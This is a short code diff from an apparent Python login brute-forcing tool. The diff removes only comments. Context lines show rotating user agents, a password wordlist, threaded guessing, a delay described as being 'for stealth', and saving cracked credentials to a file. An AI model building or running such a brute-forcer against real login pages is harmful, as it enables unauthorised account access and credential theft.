@@ -8,7 +8,7 @@ import time
 from queue import Queue
 from bs4 import BeautifulSoup
 
-# Some random User-Agents
+
 USER_AGENTS = [
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
     "Mozilla/5.0 (X11; Linux x86_64) Gecko/20100101 Firefox/115.0",
@@ -39,7 +39,7 @@ def run_brute_forcer():
         print("\033[91m[ERROR] Password wordlist not found!\033[0m")
         return
 
-    # Auto-detect form fields if type = 2
+   
     login_fields = {"username": "username", "password": "password"}
     if attack_type == "2":
         try:
@@ -90,7 +90,7 @@ def run_brute_forcer():
 
                 print(f"\033[90m[TRY] {username}:{password}\033[0m")
 
-                # optional delay for stealth
+        
                 time.sleep(0.5)
 
             except requests.RequestException:
@@ -103,7 +103,7 @@ def run_brute_forcer():
             f.write(f"{target} -> {user}:{pwd}\n")
         print("\033[93m[+] Saved to found_creds.txt\033[0m")
 
-    # Launch threads
+
     threads = []
     thread_count = 10
     for _ in range(thread_count):
